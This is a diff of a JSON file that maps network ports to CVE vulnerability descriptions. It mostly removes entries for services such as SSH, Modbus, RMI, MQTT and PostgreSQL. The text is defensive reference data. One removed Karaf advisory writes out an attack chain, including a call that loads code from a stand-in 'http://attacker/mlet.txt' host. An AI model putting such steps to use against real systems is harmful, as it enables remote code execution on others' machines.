@@ -1,7 +1,7 @@
 {
     "date": "December 29th 2026",
     "notice": "Copyright \u00a9 1999-2026, The MITRE Corporation. CVE is a trademark and the CVE logo is a registered trademark of The MITRE Corporation. CVE Usage: MITRE hereby grants you a perpetual, worldwide, non-exclusive, no-charge, royalty-free, irrevocable copyright license to reproduce, prepare derivative works of, publicly display, publicly perform, sublicense, and distribute Common Vulnerabilities and Exposures (CVE\u2122). Any copy you make for such purposes is authorized provided that you reproduce MITRE's copyright designation and this license in any such copy.",
-    "signature": "f1d2d1bcc6856114452147522332955a842bb63c7770687f6c5b9a22d88ea029",
+    "signature": "e7cbe1b5c21a7537cc8590d8acdd075edbddde50eb508685e43c4da1c2afaef9",
     "vulnerabilities": [
         {
             "count": 0,
@@ -76,25 +76,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 3,
+            "count": 0,
             "description": "The Secure Shell (SSH) Protocol",
             "name": "ssh",
             "port": 22,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "An OpenSSH daemon listens on TCP port 22. There is a hard-coded entry in the '/etc/shadow' file in the firmware image for the 'root' user. However, in the default SSH configuration the 'PermitRootLogin' is disabled, preventing the root user from logging in via SSH. This configuration can be bypassed/changed by an attacker through multiple paths though.",
-                    "name": "CVE-2025-48416"
-                },
-                {
-                    "description": "Use of a cryptographically weak random number generator in the GenerateRandomPassword function in bosh-windows-stemcell-builder allows a remote attacker to brute-force the resulting SSH login via TCP/22. Affected versions: bosh-windows-stemcell-builder versions prior to v2019.98.",
-                    "name": "CVE-2026-47831"
-                },
-                {
-                    "description": "ChargePoint Home Flex ssh Hard-coded Credentials Authentication Bypass Vulnerability. This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of ChargePoint Home Flex EV chargers. Authentication is not required to exploit this vulnerability. The specific flaw exists within the ssh service, which listens on TCP port 22 by default. The issue results from the use of hard-coded credentials. An attacker can leverage this vulnerability to bypass authentication on the system. Was ZDI-CAN-28996.",
-                    "name": "CVE-2026-131816"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 5,
@@ -808,19 +795,6 @@
             ]
         },
         {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 81,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "An OS command injection vulnerability exists in white-labeled DVRs manufactured by TVT, affecting a custom HTTP service called 'Cross Web Server' that listens on TCP ports 81 and 82. The web interface fails to sanitize input in the URI path passed to the language extraction functionality. When the server processes a request to /language/[lang]/index.html, it uses the [lang] input unsafely in a tar extraction command without proper escaping. This allows an unauthenticated remote attacker to inject shell commands and achieve arbitrary command execution as root. Exploitation evidence was observed by the Shadowserver Foundation on 2025-02-06 UTC.",
-                    "name": "CVE-2025-34036"
-                }
-            ]
-        },
-        {
             "count": 0,
             "description": "XFER Utility",
             "name": "xfer",
@@ -965,7 +939,7 @@
             "vulnerabilities": []
         },
         {
-            "count": 4,
+            "count": 2,
             "description": "ISO-TSAP Class 0",
             "name": "iso-tsap",
             "port": 102,
@@ -978,14 +952,6 @@
                 {
                     "description": "A vulnerability has been identified in SIMATIC ET 200AL IM 157-1 PN (6ES7157-1AB00-0AB0) (All versions), SIMATIC ET 200MP IM 155-5 PN HF (6ES7155-5AA00-0AC0) (All versions >= V4.2.0), SIMATIC ET 200SP IM 155-6 MF HF (6ES7155-6MU00-0CN0) (All versions), SIMATIC ET 200SP IM 155-6 PN HA (incl. SIPLUS variants) (All versions < V1.3), SIMATIC ET 200SP IM 155-6 PN R1 (6ES7155-6AU00-0HM0) (All versions < V6.0.1), SIMATIC ET 200SP IM 155-6 PN/2 HF (6ES7155-6AU01-0CN0) (All versions >= V4.2.0 < V4.2.5), SIMATIC ET 200SP IM 155-6 PN/3 HF (6ES7155-6AU30-0CN0) (All versions < V4.2.2), SIMATIC PN/MF Coupler (6ES7158-3MU10-0XA0) (All versions), SIMATIC PN/PN Coupler (6ES7158-3AD10-0XA0) (All versions < V6.0.0), SIPLUS ET 200MP IM 155-5 PN HF (6AG1155-5AA00-2AC0) (All versions >= V4.2.0), SIPLUS ET 200MP IM 155-5 PN HF (6AG1155-5AA00-7AC0) (All versions >= V4.2.0), SIPLUS ET 200MP IM 155-5 PN HF T1 RAIL (6AG2155-5AA00-1AC0) (All versions >= V4.2.0), SIPLUS ET 200SP IM 155-6 PN HF (6AG1155-6AU01-2CN0) (All versions >= V4.2.0 < V4.2.5), SIPLUS ET 200SP IM 155-6 PN HF (6AG1155-6AU01-7CN0) (All versions >= V4.2.0 < V4.2.5), SIPLUS ET 200SP IM 155-6 PN HF T1 RAIL (6AG2155-6AU01-1CN0) (All versions >= V4.2.0 < V4.2.5), SIPLUS ET 200SP IM 155-6 PN HF TX RAIL (6AG2155-6AU01-4CN0) (All versions >= V4.2.0 < V4.2.5), SIPLUS NET PN/PN Coupler (6AG2158-3AD10-4XA0) (All versions < V6.0.0). Affected devices do not properly handle S7 protocol session disconnect requests. When receiving a valid S7 protocol Disconnect Request (COTP DR TPDU) on TCP port 102, the devices enter an improper session state. This could allow an attacker to cause the device to become unresponsive, leading to a denial-of-service condition that requires a power cycle to restore normal operation.",
                     "name": "CVE-2025-40944"
-                },
-                {
-                    "description": "The MMS BER decoder contains a boundary-handling flaw in the processing of certain fields within confirmed-request messages. When a crafted BER-encoded element is received over an established MMS session (TCP port 102), the decoder may advance its internal read position incorrectly, leading to a heap out-of-bounds read. This condition causes the MMS handling process to terminate unexpectedly, resulting in a denial-of-service.",
-                    "name": "CVE-2026-63550"
-                },
-                {
-                    "description": "The ISO Presentation layer contains a flaw in the handling of specific parameters during normal mode negotiation. A missing length check in the processing of the encoded presentation data allows an attacker controlled field with a zero length value to trigger a bounded heap over read. This condition occurs before MMS session establishment, a crafted TCP/102 connection attempt can trigger the issue. The resulting over read causes the process to terminate, leading to a denial of service condition.",
-                    "name": "CVE-2026-66360"
                 }
             ]
         },
@@ -1046,17 +1012,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
+            "count": 0,
             "description": "Post Office Protocol - Version 3",
             "name": "pop3",
             "port": 110,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "The POP3 service in YahooPOPs (aka YPOPs!) 1.6 allows a remote denial of service (reboot) via a long string to TCP port 110, a related issue to CVE-2004-1558.",
-                    "name": "CVE-2024-24736"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -3364,17 +3325,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
+            "count": 0,
             "description": "SMB file sharing (Microsoft-DS)",
             "name": "microsoft-ds",
             "port": 445,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Mikrotik RouterOS (x86) 6.40.5 through 6.49.10 (fixed in 7) allows a remote attacker to cause a denial of service (device crash) via crafted packet data to the SMB service on TCP port 445.",
-                    "name": "CVE-2024-27686"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -3825,17 +3781,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
+            "count": 0,
             "description": "Modbus Application Protocol",
             "name": "mbap",
             "port": 502,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Teco Tecomat TC700 and Foxtrot CP-1xxx PLCs running firmware before 10.0 contain an information disclosure vulnerability in the Modbus TCP server that allows unauthenticated remote attackers to read fragments of Modbus responses sent to other clients by exploiting an uninitialized response length in the exception handling path that exposes contents of a shared transmit buffer. Attackers who can reach TCP port 502 can send unsupported function codes, such as 0x2B/0x0E Read Device Identification, and repeat the request to sample register values being polled by a SCADA or HMI system, leading to disclosure of sensitive process data.",
-                    "name": "CVE-2026-135482"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -4872,21 +4823,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 2,
+            "count": 0,
             "description": "IPP (Internet Printing Protocol)",
             "name": "ipp",
             "port": 631,
             "protocol": "http",
-            "vulnerabilities": [
-                {
-                    "description": "An unauthenticated attacker who can access either the HTTP service (TCP port 80), the HTTPS service (TCP port 443), or the IPP service (TCP port 631), can leak several pieces of sensitive information from a vulnerable device. The URI path /etc/mnt_info.csv can be accessed via a GET request and no authentication is required. The returned result is a comma separated value (CSV) table of information. The leaked information includes the device\u2019s model, firmware version, IP address, and serial number.",
-                    "name": "CVE-2024-51977"
-                },
-                {
-                    "description": "An authenticated attacker may trigger a stack based buffer overflow by performing a malformed request to either the HTTP service (TCP port 80), the HTTPS service (TCP port 443), or the IPP service (TCP port 631). The malformed request will contain an empty Origin header value and a malformed Referer header value. The Referer header value will trigger a stack based buffer overflow when the host value in the Referer header is processed and is greater than 64 bytes in length.",
-                    "name": "CVE-2024-51979"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -5857,19 +5799,6 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 831,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "A remote file disclosure vulnerability exists in EasyCafe Server 2.2.14, exploitable by unauthenticated remote attackers via TCP port 831. The server listens for a custom protocol where opcode 0x43 can be used to request arbitrary files by absolute path. If the file exists and is accessible, its content is returned without authentication. This flaw allows attackers to retrieve sensitive files such as system configuration, password files, or application data.",
-                    "name": "CVE-2025-34119"
-                }
-            ]
-        },
-        {
             "count": 0,
             "description": "dhcp-failover 2",
             "name": "dhcp-failover2",
@@ -6611,21 +6540,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 2,
+            "count": 0,
             "description": "RMI Registry",
             "name": "rmiregistry",
             "port": 1099,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Java object deserialization issue in Jackrabbit webapp/standalone on all platforms allows attacker to remotely execute code via RMIVersions up to (including) 2.20.10 (stable branch) and 2.21.17 (unstable branch) use the component 'commons-beanutils', which contains a class that can be used for remote code execution over RMI. Users are advised to immediately update to versions 2.20.11 or 2.21.18. Note that earlier stable branches (1.0.x .. 2.18.x) have been EOLd already and do not receive updates anymore. In general, RMI support can expose vulnerabilities by the mere presence of an exploitable class on the classpath. Even if Jackrabbit itself does not contain any code known to be exploitable anymore, adding other components to your server can expose the same type of problem. We therefore recommend to disable RMI access altogether (see further below), and will discuss deprecating RMI support in future Jackrabbit releases. How to check whether RMI support is enabledRMI support can be over an RMI-specific TCP port, and over an HTTP binding. Both are by default enabled in Jackrabbit webapp/standalone. The native RMI protocol by default uses port 1099. To check whether it is enabled, tools like 'netstat' can be used to check. RMI-over-HTTP in Jackrabbit by default uses the path '/rmi'. So when running standalone on port 8080, check whether an HTTP GET request on localhost:8080/rmi returns 404 (not enabled) or 200 (enabled). Note that the HTTP path may be different when the webapp is deployed in a container as non-root context, in which case the prefix is under the user's control. Turning off RMIFind web.xml (either in JAR/WAR file or in unpacked web application folder), and remove the declaration and the mapping definition for the RemoteBindingServlet: <servlet> <servlet-name>RMI</servlet-name> <servlet-class>org.apache.jackrabbit.servlet.remote.RemoteBindingServlet</servlet-class> </servlet> <servlet-mapping> <servlet-name>RMI</servlet-name> <url-pattern>/rmi</url-pattern> </servlet-mapping> Find the bootstrap.properties file (in $REPOSITORY_HOME), and set rmi.enabled=false and also remove rmi.host rmi.port rmi.url-pattern If there is no file named bootstrap.properties in $REPOSITORY_HOME, it is located somewhere in the classpath. In this case, place a copy in $REPOSITORY_HOME and modify it as explained.",
-                    "name": "CVE-2023-37895"
-                },
-                {
-                    "description": "Apache Karaf exposes a JMX MBeanServer guarded by KarafMBeanServerGuard, which enforces role-based access control (RBAC) on MBean operations invoked over the remote JMX connector (RMI registry/server, enabled by default on ports 1099 and 44444). The guard is implemented as a java.lang.reflect.Proxy around the MBeanServer, and only forwards a fixed list of operation names to the RBAC check, defined in MBeanInvocationHandler#guarded: private final List<String> guarded = Collections.unmodifiableList( Arrays.asList('invoke', 'getAttribute', 'getAttributes', 'setAttribute', 'setAttributes')); The MBean lifecycle operations MBeanServer#createMBean, #registerMBean and #unregisterMBean are not in this list. Calls to these methods are forwarded directly to the underlying MBeanServer with no role check at all, regardless of the roles configured in etc/jmx.acl.*.cfg. As a result, any user who can authenticate to the JMX endpoint, including a user holding only the least-privileged 'viewer' role, can call createMBean() to instantiate an arbitrary class as a MBean, and unregisterMBean() to remove it again afterwards, with no authorization check and no audit log entry (logging in KarafMBeanServerGuard only occurs on the RBAC-denial path, which this bypass never reaches). This is significant because javax.management.loading.MLet, a standard JDK MBean, can be instantiated this way. MLet acts as a remote classloader: its getMBeansFromURL(URL) operation fetches an MLet text file from an attacker-controlled URL and instantiates and registers the classes it lists as new MBeans in the target JVM. Reaching this operation still goes through KarafMBeanServerGuard's existing 'invoke' check, but the default etc/jmx.acl.cfg grants the 'viewer' role to any method name matching the wildcard rule 'get* = viewer', a heuristic intended for read-only getters. Because 'getMBeansFromURL' happens to start with 'get', it also matches that rule, so a default installation grants 'viewer' callers permission to invoke it without any Karaf-specific ACL naming MLet at all. Combined with the createMBean gap, this gives a 'viewer'-role JMX client a path to remote code execution to the Karaf JVM: * Authenticate to JMX as any user with any role (e.g. 'viewer'). * mbs.createMBean('javax.management.loading.MLet', objectName) is not in GUARDED_OPERATIONS, no RBAC check, MLet is instantiated and registered. * mbs.invoke(objectName, 'getMBeansFromURL', new Object[]{'http://attacker/mlet.txt'}, ...) is guarded, but the method name matches the default 'get* = viewer' ACL rule, so permitted. * The remote .mlet file is fetched and its listed classes are loaded and registered as new MBeans, running attacker-supplied code in the Karaf JVM. * mbs.unregisterMBean(objectName) can be used to remove the MLet afterwards, also not in GUARDED_OPERATIONS, no RBAC check, no audit trail. The fix adds createMBean, registerMBean and unregisterMBean to the guarded operation list, resolves required roles for them from the jmx.acl* configuration by ObjectName and (for createMBean/registerMBean) MBean class name, and ships default etc/jmx.acl.cfg entries restricting all three operations to the 'admin' role. This allows deployments to also write class-name-specific rule, e.g.: createMBean(java.lang.String)[/javax\\.management\\.loading\\..*/] = admin Apache Karaf users should upgrade to 4.4.12 or 4.5.0 or later, once released, as soon as possible. Until an upgrade is available, restrict network access to the JMX RMI registry/server ports (1099/44444) to trusted hosts, or avoid issuing any non-'admin' JMX credentiels.",
-                    "name": "CVE-2026-92142"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -11012,21 +10932,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 2,
+            "count": 0,
             "description": "Message Queuing Telemetry Transport Protocol",
             "name": "mqtt",
             "port": 1883,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Trueview TI8161 6.0.23.4 is vulnerable to information disclosure due to the transmission of MQTT communications in plaintext over TCP port 1883. An unauthenticated attacker with access to the same network segment can intercept MQTT traffic and obtain sensitive device information and operational data, including device identifiers, message metadata, and control-related information.",
-                    "name": "CVE-2026-79390"
-                },
-                {
-                    "description": "No authentication exists in the MQTT service of Trueview 6.0.23.4. The MQTT broker accepts client connections on TCP port 1883 without requiring authentication, allowing a remote attacker with network access to establish an MQTT session and perform unauthorized publish or subscribe operations.",
-                    "name": "CVE-2026-79391"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -11373,21 +11284,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 2,
+            "count": 0,
             "description": "Real-Time Messaging Protocol (RTMP)",
             "name": "rtmp",
             "port": 1935,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "FreeSWITCH is a Software Defined Telecom Stack enabling the digital transformation from proprietary telecom switches to a software implementation that runs on any commodity hardware. Prior to 1.11.2, rtmp_handle_control() rendered an RTMP user-control message into a 200-byte stack buffer using an unbounded sprintf loop controlled by the wire message length. A body of roughly 70 bytes or more overflowed the stack before any RTMP login, because the handshake authenticates neither side. The flaw affects deployments that build and load mod_rtmp, which is disabled in the stock build and configuration but commonly exposes a listener on TCP port 1935 when enabled. One unauthenticated message can crash FreeSWITCH and end every active call; the constrained ASCII hex output has not yielded control-flow hijacking. This issue is fixed in version 1.11.2.",
-                    "name": "CVE-2026-116567"
-                },
-                {
-                    "description": "FreeSWITCH is a Software Defined Telecom Stack enabling the digital transformation from proprietary telecom switches to a software implementation that runs on any commodity hardware. Prior to 1.11.2, rtmp_rtmp2rtpH264() trusted the length prefix of each inbound H.264 NAL unit without checking it against the bytes remaining in the RTMP message. An oversized declared unit underflowed the unsigned remaining-byte counter and advanced the parser beyond its receive buffer, where the next length-prefix read could crash the process. The flaw affects deployments that build and load mod_rtmp and accept video call sessions, commonly on TCP port 1935; placing the call requires a directory login where auth-calls is true, while no credentials are required where auth-calls is absent or false. A remote client can terminate FreeSWITCH and every active call, but the defect supplies no write primitive and memory disclosure has not been demonstrated. This issue is fixed in version 1.11.2.",
-                    "name": "CVE-2026-116568"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -13870,17 +13772,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
+            "count": 0,
             "description": "RPC interface for Docker Swarm",
             "name": "swarm",
             "port": 2377,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Brocade SANnav before v2.3.0a lacks protection mechanisms on port 2377/TCP and 7946/TCP, which could allow an unauthenticated attacker to sniff the SANnav Docker information.",
-                    "name": "CVE-2024-4159"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -18779,17 +18676,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
+            "count": 0,
             "description": "HTTP proxy (Squid)",
             "name": "http-proxy",
             "port": 3128,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "An authentication bypass vulnerability exists in GFI Kerio Control 9.4.5 due to insecure default proxy configuration and weak access control in the GFIAgent service. The non-transparent proxy on TCP port 3128 can be used to forward unauthenticated requests to internal services such as GFIAgent, bypassing firewall restrictions and exposing internal management endpoints. This enables unauthenticated attackers to access the GFIAgent service on ports 7995 and 7996, retrieve the appliance UUID, and issue administrative requests via the proxy. Exploitation results in full administrative access to the Kerio Control appliance.",
-                    "name": "CVE-2025-34069"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -26689,17 +26581,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
+            "count": 0,
             "description": "Selenium Grid (WebDriver)",
             "name": "selenium",
             "port": 4444,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Hisense VIDAA Smart TV firmware V0000.01.00a.P0220 contains an unauthenticated access vulnerability where a QA build of the Google Cobalt browser engine exposes the WebDriver automation server on TCP port 4444 across all network interfaces without any authentication or pairing requirement. A LAN-adjacent attacker can connect to the exposed WebDriver service to execute arbitrary JavaScript, read and exfiltrate sensitive localStorage data including ACR telemetry, MAC addresses, ad-service credentials, and location data, inject persistent content onto the display, and access the window.hisense native bridge to perform filesystem read/write and system-state operations.",
-                    "name": "CVE-2026-123993"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -27382,17 +27269,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
+            "count": 0,
             "description": "Gearman Job Queue System",
             "name": "gearman",
             "port": 4730,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "openITCOCKPIT is an open source monitoring tool built for different monitoring engines like Nagios, Naemon and Prometheus. Versions 5.3.1 and below contain an unsafe deserialization sink in the Gearman worker implementation. The worker function registered as oitc_gearman calls PHP's unserialize() on job payloads without enforcing class restrictions or validating data origin. While the intended deployment assumes only trusted internal components enqueue Gearman jobs, this trust boundary is not enforced in application code. In environments where the Gearman service or worker is exposed to untrusted systems, an attacker may submit crafted serialized payloads to trigger PHP Object Injection in the worker process. This vulnerability is exploitable when Gearman listens on non-local interfaces, network access to TCP/4730 is unrestricted, or untrusted systems can enqueue jobs. Default, correctly hardened deployments may not be immediately exploitable, but the unsafe sink remains present in code regardless of deployment configuration. Enforcing this trust boundary in code would significantly reduce risk and prevent exploitation in misconfigured environments. This issue has been fixed in version 5.4.0.",
-                    "name": "CVE-2026-24891"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -27985,19 +27867,6 @@
             "port": 4991,
             "protocol": "tcp",
             "vulnerabilities": []
-        },
-        {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 4998,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "A vulnerability has been identified in Desigo CC (All versions if access from Installed Clients to Desigo CC server is allowed from networks outside of a highly protected zone), Desigo CC (All versions if access from Installed Clients to Desigo CC server is only allowed within highly protected zones). The affected server application fails to authenticate specific client requests. Modification of the client binary could allow an unauthenticated remote attacker to execute arbitrary SQL queries on the server database via the event port (default: 4998/tcp)",
-                    "name": "CVE-2024-23815"
-                }
-            ]
         },
         {
             "count": 0,
@@ -29632,17 +29501,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
+            "count": 0,
             "description": "PostgreSQL Database",
             "name": "postgresql",
             "port": 5432,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "In Ruckus Network Director (RND) < 4.5.0.54, the OVA appliance contains hardcoded credentials for the ruckus PostgreSQL database user. In the default configuration, the PostgreSQL service is accessible over the network on TCP port 5432. An attacker can use the hardcoded credentials to authenticate remotely, gaining superuser access to the database. This allows creation of administrative users for the web interface, extraction of password hashes, and execution of arbitrary OS commands.",
-                    "name": "CVE-2025-67304"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -30155,19 +30019,6 @@
             "port": 5646,
             "protocol": "tcp",
             "vulnerabilities": []
-        },
-        {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 5665,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Icinga 2 is an open source monitoring system. Prior to 2.14.9, 2.15.4, and 2.16.2, parsing deeply nested JSON can exhaust the call stack because nesting depth is not bounded. The affected JSON parsing paths are reachable by unauthenticated network clients through the Icinga 2 service on TCP port 5665, allowing a remote attacker to crash the process, while possible code execution has not been demonstrated. This issue is fixed in versions 2.14.9, 2.15.4, and 2.16.2.",
-                    "name": "CVE-2026-61551"
-                }
-            ]
         },
         {
             "count": 0,
@@ -30944,19 +30795,6 @@
             "port": 6066,
             "protocol": "tcp",
             "vulnerabilities": []
-        },
-        {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 6067,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "DriveLock Directory Traversal Information Disclosure Vulnerability. This vulnerability allows remote attackers to disclose sensitive information on affected installations of DriveLock. Authentication is not required to exploit this vulnerability. The specific flaw exists within the web service, which listens on TCP port 6067 by default. The issue results from the lack of proper validation of a user-supplied path prior to using it in file operations. An attacker can leverage this vulnerability to disclose information in the context of the service account. Was ZDI-CAN-28722.",
-                    "name": "CVE-2026-5491"
-                }
-            ]
         },
         {
             "count": 0,
@@ -32359,19 +32197,6 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 6808,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "SiYuan versions before 3.7.4 contain an unthrottled brute-force vulnerability in the Publish Service Basic Auth implementation (PublishServiceTransport.RoundTrip() in kernel/server/proxy/publish.go). The Publish Service runs on a separate, unauthenticated-by-default listener (default TCP port 6808) and gates named publish-viewer accounts (Conf.Publish.Auth.Accounts) with Basic Auth that has no rate limiting, per-account lockout, or backoff. Unauthenticated remote attackers can submit unlimited password guesses against named accounts to gain access to published notes/notebooks.",
-                    "name": "CVE-2026-74868"
-                }
-            ]
-        },
-        {
             "count": 0,
             "description": "PenTBox Secure IM Protocol",
             "name": "pentbox-sim",
@@ -33060,32 +32885,6 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 7373,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "An improper access control vulnerability exists in the Cisco Intersight Device Connector for Nutanix Prism Central. The service exposes an API passthrough endpoint on TCP port 7373 that is accessible within the network scope of the deployment environment without authentication. An unauthenticated attacker with network access can exploit this vulnerability by sending crafted requests to the exposed endpoint to enumerate cluster metadata, including virtual machine information and cluster configuration details. While the API primarily supports read-only operations, it also allows certain cluster maintenance workflows to be invoked. Although this vulnerability does not allow persistent modification of system configurations or access to credentials or sensitive user data, successful exploitation may result in disruption of active workloads, leading to loss of service availability within the affected environment.",
-                    "name": "CVE-2026-5944"
-                }
-            ]
-        },
-        {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 7375,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Seagull Software BarTender 2010, 2016, and 2019 contain an unauthenticated remote code execution vulnerability in the .NET Remoting service exposed on TCP port 7375 via BtSystem.Service.exe. The service registers an unauthenticated singleton endpoint \u2014 BarTenderSystem for BarTender 2016 <= R9, and DataServiceSingleton for BarTender 2019 <= R10 \u2014 configured with BinaryServerFormatterSinkProvider and TypeFilterLevel set to Full. An unauthenticated remote attacker can exploit .NET Remoting object unmarshalling to read or write arbitrary files on the server using the .NET WebClient class, or coerce NTLMv2 authentication by supplying a UNC path to an attacker-controlled server, enabling sensitive credential disclosure, remote code execution, or lateral movement depending on service account privileges and network environment. The service runs in the context of NT AUTHORITY\\\\SYSTEM. This vulnerability is corrected in BarTender 12.0.1. Users of affected releases should upgrade to BarTender 12.0.1 or later.",
-                    "name": "CVE-2026-25550"
-                }
-            ]
-        },
-        {
             "count": 0,
             "description": "mind-file system server",
             "name": "mindfilesys",
@@ -33270,19 +33069,6 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 7541,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "Upsonic Cloudpickle Deserialization of Untrusted Data Remote Code Execution Vulnerability. This vulnerability allows remote attackers to execute arbitrary code on affected installations of Upsonic. Authentication is not required to exploit this vulnerability. The specific flaw exists within the add_tool endpoint, which listens on TCP port 7541 by default. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the service account. Was ZDI-CAN-26845.",
-                    "name": "CVE-2026-0773"
-                }
-            ]
-        },
-        {
             "count": 0,
             "description": "Saratoga Transfer Protocol",
             "name": "saratoga",
@@ -33315,17 +33101,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 1,
+            "count": 0,
             "description": "Broadband Forum CWMP",
             "name": "cwmp",
             "port": 7547,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "In AXESS ACS (Auto Configuration Server) through 5.2.0, unsanitized user input in the TR069 API allows remote unauthenticated attackers to cause a permanent Denial of Service via crafted TR069 requests on TCP port 9675 or 7547. Rebooting does not resolve the permanent Denial of Service.",
-                    "name": "CVE-2024-56316"
-                }
-            ]
+            "vulnerabilities": []
         },
         {
             "count": 0,
@@ -34119,19 +33900,6 @@
             "port": 8016,
             "protocol": "tcp",
             "vulnerabilities": []
-        },
-        {
-            "count": 1,
-            "description": "",
-            "name": "",
-            "port": 8018,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "GFI Archiver Store Service Deserialization of Untrusted Data Remote Code Execution Vulnerability. This vulnerability allows remote attackers to execute arbitrary code on affected installations of GFI Archiver. Authentication is required to exploit this vulnerability. The specific flaw exists within the Store Service, which listens on TCP port 8018 by default. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of SYSTEM. Was ZDI-CAN-24331.",
-                    "name": "CVE-2024-11949"
-                }
-            ]
         },
         {
             "count": 0,
@@ -35412,23 +35180,6 @@
             "vulnerabilities": []
         },
         {
-            "count": 2,
-            "description": "",
-            "name": "",
-            "port": 8887,
-            "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "The dsrcts_server service listens on TCP port 8887 without authentication. It accepts a port number and data from network requests and uses them to create files under /var/run/. The service runs with root privileges and does not validate existing symbolic links before writing to files. Consequently, a remote unauthenticated attacker could exploit a pre-existing symbolic link to create or overwrite files with attacker-controlled content, potentially affecting files targeted through symbolic links. This results in an unauthenticated root-privileged file write vulnerability in the Lantronix EDS5000.",
-                    "name": "CVE-2026-147700"
-                },
-                {
-                    "description": "The dsrcts_server service listens on TCP port 8887 and exposes critical file creation functionality without requiring authentication. It accepts a port number and data from network requests and uses them to create files under /var/run/. Since the service runs with root privileges and does not enforce authentication, a remote unauthenticated attacker can invoke these sensitive operations and potentially create or overwrite files with attacker-controlled content, resulting in unauthorized file operations with root privileges.",
-                    "name": "CVE-2026-147701"
-                }
-            ]
-        },
-        {
             "count": 4,
             "description": "HTTP alternate (Jupyter)",
             "name": "http-alt",
@@ -35598,21 +35349,12 @@
             "vulnerabilities": []
         },
         {
-            "count": 2,
+            "count": 0,
             "description": "Portainer, MinIO, SonarQube, Graylog or ClickHouse",
             "name": "http-alt",
             "port": 9000,
             "protocol": "tcp",
-            "vulnerabilities": [
-                {
-                    "description": "ClickHouse\u00ae is an open-source column-oriented database management system that allows generating analytical data reports in real-time. A heap buffer overflow issue was discovered in ClickHouse server. An attacker could send a specially crafted payload to the native interface exposed by default on port 9000/tcp, triggering a bug in the decompression logic of T64 codec that crashes the ClickHouse server process. This attack does not require authentication. Note that this exploit can also be triggered via HTTP protocol, however, the attacker will need a valid credential as the HTTP authentication take places first. This issue has been fixed in version 23.10.2.13-stable, 23.9.4.11-stable, 23.8.6.16-lts and 23.3.16.7-lts.",
-                    "name": "CVE-2023-47118"
-                },
-                {
